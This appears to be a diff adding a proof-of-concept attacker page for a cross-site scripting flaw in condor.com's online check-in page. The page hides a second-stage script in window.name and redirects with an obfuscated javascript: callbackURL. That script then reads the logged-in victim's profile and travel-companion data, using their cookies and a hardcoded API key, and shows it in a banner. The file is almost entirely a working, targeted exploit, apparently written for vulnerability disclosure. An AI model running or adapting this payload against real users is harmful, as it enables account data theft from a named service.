@@ -1,0 +1,31 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Attacker page (PoC)</title>
+<script>
+var STAGE2 =
+  "top['poc']='ran-in-'+location.origin;" +
+  "(async function(){" +
+  "  var H={'X-Api-Key':'8CAnlklPUf9xgCusAweog6WxXJNm2ug5FVrOPrUe','X-Client-Context':'mycondor'};" +
+  "  var r=await fetch('https://data.condor.com/myCondorAccount/profile',{credentials:'include',headers:H});" +
+  "  var d=await r.json();" +
+  "  var t=await fetch('https://data.condor.com/myCondorAccount/travelCompanions',{credentials:'include',headers:H});" +
+  "  var c=await t.text();" +
+  "  var b=document.createElement('div');" +
+  "  b.setAttribute('style','position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#b00020;color:#fff;font:14px monospace;padding:12px;white-space:pre-wrap');" +
+  "  b.textContent='PWNED - JavaScript executed in '+location.origin+'\n\nprofile HTTP '+r.status+':\n'+JSON.stringify(d)+'\n\ntravelCompanions HTTP '+t.status+':\n'+c;" +
+  "  document.documentElement.appendChild(b);" +
+  "})();";
+
+window.name = STAGE2;
+
+var callbackURL =
+  "javascript:top['wi'+'ndow']['loc'+'ation']='ja'+'vascript:'+top['wi'+'ndow']['na'+'me'];void 0;//";
+
+setTimeout(function () {
+  location.href =
+    'https://www.condor.com/de-de/live/online-check-in/' +
+    '?token=FAKEPOC1&deliveryId=FAKEPOC1' +
+    '&callbackURL=' + encodeURIComponent(callbackURL);
+}, 300);
+</script>
+<p>Attacker page: redirecting this tab to the vulnerable condor.com page...</p>
